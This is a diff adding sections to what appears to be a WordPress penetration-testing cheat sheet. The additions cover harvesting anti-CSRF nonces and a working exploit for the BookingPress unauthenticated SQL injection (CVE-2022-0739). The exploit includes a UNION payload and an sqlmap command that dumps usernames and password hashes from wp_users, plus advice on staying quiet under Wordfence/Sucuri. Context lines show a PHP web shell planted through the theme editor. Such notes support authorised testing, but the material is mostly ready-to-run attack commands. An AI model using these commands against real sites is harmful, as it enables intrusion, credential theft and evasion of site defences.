@@ -731,13 +731,67 @@ wpscan --url http://<TARGET> --passwords pass.txt --usernames admin --max-thread
 
 ```bash
 # CVE-2021-24762 (Perfmatters < 1.8.5) — auth options update
-# CVE-2022-0739 (BookingPress < 1.0.11) — unauth SQLi
+# CVE-2022-0739 (BookingPress < 1.0.11) — unauth SQLi — see below
 # CVE-2024-25600 (Bricks Builder < 1.9.6.1) — unauth RCE
 # Always reference: https://wpscan.com/vulnerabilities or wpscan API
 
 # Generic plugin RCE template (after auth admin/editor):
 # Theme editor → 404.php → paste <?php system($_GET['c']); ?> → /wp-content/themes/<theme>/404.php?c=id
 ```
+
+### Nonce Harvesting
+
+`_wpnonce` is an anti-CSRF token bound to user + action, valid ~12h (two windows accepted, so up to 24h). `wp_ajax_nopriv_*` actions mint them for anonymous visitors — an unauth bug stays unauth, you just have to present a live token.
+
+```bash
+PAGE=http://<TARGET>/<PAGE_EMBEDDING_THE_PLUGIN>/
+
+curl -s "$PAGE" | grep -oP 'name="_wpnonce"\s+value="\K[a-f0-9]+'
+curl -s "$PAGE" | grep -oP '_wpnonce=\K[a-f0-9]+'
+curl -s "$PAGE" | grep -oP '"nonce":"\K[a-f0-9]+'
+curl -s "$PAGE" | grep -oP "nonce:'\K[a-f0-9]+"
+
+curl -s -b cookies.txt "http://<TARGET>/wp-admin/<PAGE>.php" | grep -oP '"nonce":"\K[a-f0-9]+'
+curl -s -b cookies.txt "http://<TARGET>/wp-admin/" | grep -oP 'wpApiSettings.*?"nonce":"\K[a-f0-9]+'   # REST → send as X-WP-Nonce
+```
+
+sqlmap can re-fetch it per request:
+
+```bash
+sqlmap -u "http://<TARGET>/wp-admin/admin-ajax.php" \
+  --data="action=<ACTION>&_wpnonce=<NONCE>&<PARAM>=1" \
+  --csrf-token="_wpnonce" --csrf-url="$PAGE"
+```
+
+> **Gotcha:** `--csrf-url` scrapes HTML form inputs only — a nonce emitted inside an inline `<script>` JSON blob (`wp_localize_script`) is never found. Grab it manually instead; one value covers a full run.
+
+> **Gotcha:** HTTP 200 with a body of `0` or `-1` is `check_ajax_referer()` rejecting the nonce, not a dead injection point. Re-grab and replay before concluding the param isn't vulnerable.
+
+> **OPSEC:** failed `check_ajax_referer` calls surface in Wordfence/Sucuri as blocked AJAX; the `--dump` request volume is the loud part, not the nonce fetch.
+
+### CVE-2022-0739 — BookingPress < 1.0.11 Unauth SQLi
+
+`bookingpress_front_get_category_services` is registered `nopriv`; `total_service` reaches the query unquoted and inside a closed parenthesis. Nonce is on the public page hosting the booking shortcode, as `nonce:'<10 hex>'` in a JS object literal.
+
+```bash
+NONCE=$(curl -s "$PAGE" | grep -oP "nonce:'\K[a-f0-9]+" | head -1)
+
+curl -s -X POST http://<TARGET>/wp-admin/admin-ajax.php \
+  --data-urlencode "action=bookingpress_front_get_category_services" \
+  --data-urlencode "_wpnonce=$NONCE" \
+  --data-urlencode "category_id=33" \
+  --data-urlencode "total_service=-1) UNION ALL SELECT 1,2,<PAYLOAD>,4,5,6,7,8,9-- -" \
+  | grep -oP '(?<="bookingpress_service_name":")[^"]+'
+
+sqlmap -u "http://<TARGET>/wp-admin/admin-ajax.php" \
+  --data="action=bookingpress_front_get_category_services&_wpnonce=$NONCE&category_id=33&total_service=1" \
+  -p total_service \
+  --prefix="-1)" --suffix="-- -" \
+  --dbms=mysql --technique=U --union-cols=9 \
+  --batch -D <DB> -T wp_users -C user_login,user_pass --dump
+```
+
+> **Gotcha:** 9 columns on 1.0.10, column 3 (`bookingpress_service_name`) is the reflected channel — verify by iterating `seq 1 $n | paste -sd,` until the response stops returning `[]`. Without `--prefix`/`--suffix` sqlmap has to rediscover the parenthesis wrapper; without `--technique=U` it burns minutes on time-based probing.
 
 ### Post-Exploit
 
